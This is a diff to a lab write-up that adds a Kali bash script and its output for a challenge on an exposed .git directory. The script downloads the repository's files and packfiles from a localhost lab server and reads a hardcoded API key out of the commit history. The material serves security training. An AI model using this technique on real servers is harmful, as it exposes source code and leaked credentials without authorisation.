@@ -153,10 +153,10 @@ $ python3 solves/s41_git.py
     packed-refs          -> 200
     refs/heads/main      -> 404
     objects/info/packs   -> 200
-    packs listed: ['pack-9bd6f45d497ff1f46991f0b78dd44a2f05ac2ed3.pack']
+    packs listed: ['pack-ed7946d7bde881b200ff76cd5f522703fdd71459.pack']
 [*] Repository rebuilt. Read the history
-    git log: 7b5699f move API key to environment
-6afefd3 initial deploy
+    git log: a2db822 move API key to environment
+7f5606e initial deploy
     settings.py history: --- a/settings.py
 +++ b/settings.py
 -API_KEY = 'FLAG{git_history_never_forgets}'
@@ -175,6 +175,47 @@ $ python3 solves/s41_git.py
 **Lesson from building this lab:** our first run failed with an empty `git log`, because git refuses to treat a directory as a repository unless `.git/refs/` exists, even when it's empty. The solve now creates `refs/heads`, `refs/tags` and `objects/` first; `git_dumper.py` does the same.
 
 **Same result with the toolkit** (tested): `python3 git_dumper.py http://localhost:5000/deploy/.git/ out/`, then `git -C out log -p` shows the key.
+
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s41 -->
+_File: `challenges/web/scripts/lab/solves/s41_git.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 41 Exposed .git from a Kali terminal: confirm with curl, then download with wget (or git-dumper) and read
+# the history. Refs are packed, so follow objects/info/packs to the packfile.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+R=http://localhost:5000/deploy
+curl -s $R/.git/HEAD
+W=$(mktemp -d); mkdir -p $W/repo/.git/{refs/heads,refs/tags,objects/pack,objects/info}; cd $W/repo/.git
+for f in HEAD config packed-refs objects/info/packs; do curl -sf -o "$f" "$R/.git/$f" || echo "    missing: $f"; done
+for p in $(grep -o 'pack-[0-9a-f]*.pack' objects/info/packs); do
+  curl -sf -o objects/pack/$p "$R/.git/objects/pack/$p"; curl -sf -o objects/pack/${p%.pack}.idx "$R/.git/objects/pack/${p%.pack}.idx"
+done
+cd ..; git log --oneline --all
+git log -p --all -- settings.py | grep -E '^[-+][A-Z_]+' | tee /tmp/wk/w41
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w41 | head -1)"
+```
+<!-- END demo-kali s41 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s41 -->
+```text
+$ bash solves/s41_git.sh
+ref: refs/heads/main
+a2db822 move API key to environment
+7f5606e initial deploy
+-API_KEY = 'FLAG{git_history_never_forgets}'
++API_KEY = os.environ['API_KEY']
++DEBUG = False
++API_KEY = 'FLAG{git_history_never_forgets}'
+[+] FLAG: FLAG{git_history_never_forgets}
+```
+<!-- END demo-kali-output s41 -->
 
 ## Troubleshooting and advanced approaches
 
